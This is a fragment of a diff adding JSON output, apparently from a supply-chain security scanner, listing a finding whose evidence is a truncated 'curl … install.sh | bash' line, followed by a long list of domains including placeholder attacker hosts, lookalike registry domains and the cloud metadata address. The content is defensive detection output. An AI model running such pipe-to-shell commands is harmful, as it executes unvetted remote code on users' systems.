+      "evidence": "curl … install.sh | bash",
+      "file_sha256": "940d5217dba47204edcf153259e72f18d4f1011ef74ddc42324632ff58e7919a"
+    }
+  ],
+  "flags": [],
+  "domains": [
+    "10.0.0.1",
+    "127.0.0.1",
+    "169.254.169.254",
+    "93.184.215.14",
+    "accounts.example.test",
+    "api.cloudflare.com",
+    "api.example",
+    "api.github.com",
+    "api.openai.com",
+    "api.pwnedpasswords.com",
+    "app.example.com",
+    "app.test",
+    "artificialintelligenceact.eu",
+    "atlas.mitre.org",
+    "bandit.readthedocs.io",
+    "billing.example.test",
+    "bitbucket.org",
+    "blog.trailofbits.com",
+    "caddyserver.com",
+    "chat.example.com",
+    "cheatsheetseries.owasp.org",
+    "cloudsecurityalliance.org",
+    "codeload.github.com",
+    "collect.example",
+    "confidentialcomputing.io",
+    "creativecommons.org",
+    "csrc.nist.gov",
+    "cve.mitre.org",
+    "cyclonedx.org",
+    "datatracker.ietf.org",
+    "developers.openai.com",
+    "docs.anthropic.com",
+    "docs.cohere.com",
+    "docs.djangoproject.com",
+    "docs.docker.com",
+    "docs.oasis-open.org",
+    "e.example",
+    "elsewhere.example",
+    "eur-lex.europa.eu",
+    "evil.example",
+    "example.com",
+    "example.invalid",
+    "example.org",
+    "example.test",
+    "expressjs.com",
+    "fedramp.gov",
+    "genai.owasp.org",
+    "git-scm.com",
+    "github.com",
+    "github.com.example.net",
+    "github.com.helper",
+    "gitlab.com",
+    "haveibeenpwned.com",
+    "ietf.org",
+    "json-schema.org",
+    "json.schemastore.org",
+    "modelcontextprotocol.io",
+    "nginx.org",
+    "nvlpubs.nist.gov",
+    "objects.example.net",
+    "openid.net",
+    "orcid.org",
+    "osv-vulnerabilities.storage.googleapis.com",
+    "owasp.org",
+    "platform.openai.com",
+    "pypi.org",
+    "raw.githubusercontent.com",
+    "registry-1.docker.io",
+    "registry.npmjs.org",
+    "registry.npmjs.org.example.com",
+    "relay.example.test",
+    "render.com",
+    "rubygems.org",
+    "schemas.openid.net",
+    "schemastore.azurewebsites.net",
+    "scoop.sh",
+    "sh.rustup.rs",
+    "shop.example",
+    "socket.example",
+    "stackvet.dev",
+    "sv-other-idp.invalid",
+    "sv-unlock.invalid",
+    "t.example",
+    "tools.example.test",
+    "tracker.example",
+    "vercel.com",
+    "weather.example",
+    "www.cisa.gov",
+    "www.contributor-covenant.org",
+    "www.docker.com",
+    "www.doi.org",
+    "www.first.org",
+    "www.github.com",
+    "www.iso.org",
+    "www.ndss-symposium.org",
+    "www.nist.gov",
+    "www.w3.org",
+    "x.invalid",
+    "x.test",
+    "your-app.example.com"
+  ],
+  "install_script": false,
+  "score": "high"
+}
